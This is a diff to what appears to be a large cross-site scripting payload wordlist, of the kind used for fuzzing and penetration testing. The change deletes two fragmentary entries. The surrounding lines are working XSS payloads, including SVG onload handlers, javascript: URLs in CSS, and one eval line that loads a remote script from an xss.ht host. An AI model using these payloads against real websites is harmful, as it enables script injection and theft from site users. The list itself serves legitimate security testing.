@@ -1785,7 +1785,6 @@ ${alert(1)}
 <style>li {list-style-image: url("javascript:document.vulnerable=true;");</STYLE><UL><LI>XSS
 <style>p[foo=bar{}*{-o-link:'javascript:javascript:alert(1)'}{}*{-o-link-source:current}]{color:red};</style>
 <svG/x=">"/oNloaD=confirm()//
-<svg
 <svg </onload ="1> (_=alert,_(1)) "">
 <svg contentScriptType=text/vbs><script>MsgBox+1
 <svg id=`x`onload=alert(1)>
@@ -2095,7 +2094,6 @@ javascript:alert("hellox worldss")
 javascript:alert()//--></script></textarea></style></title><a"//' onclick=alert()//>*/alert()/*
 javascript:alert(1)//INJECTX
 javascript:eval('var a=document.createElement(\'script\');a.src=\'https://hackeroneofjaaah.xss.ht\';document.body.appendChild(a)')
-onload=alert(1)>
 onmouseover="document.cookie=true;">//INJECTX
 p=<svg 1='&q='onload='/*&r=*/alert(1)'>
 p=<svg/1='&q='onload=alert(1)>
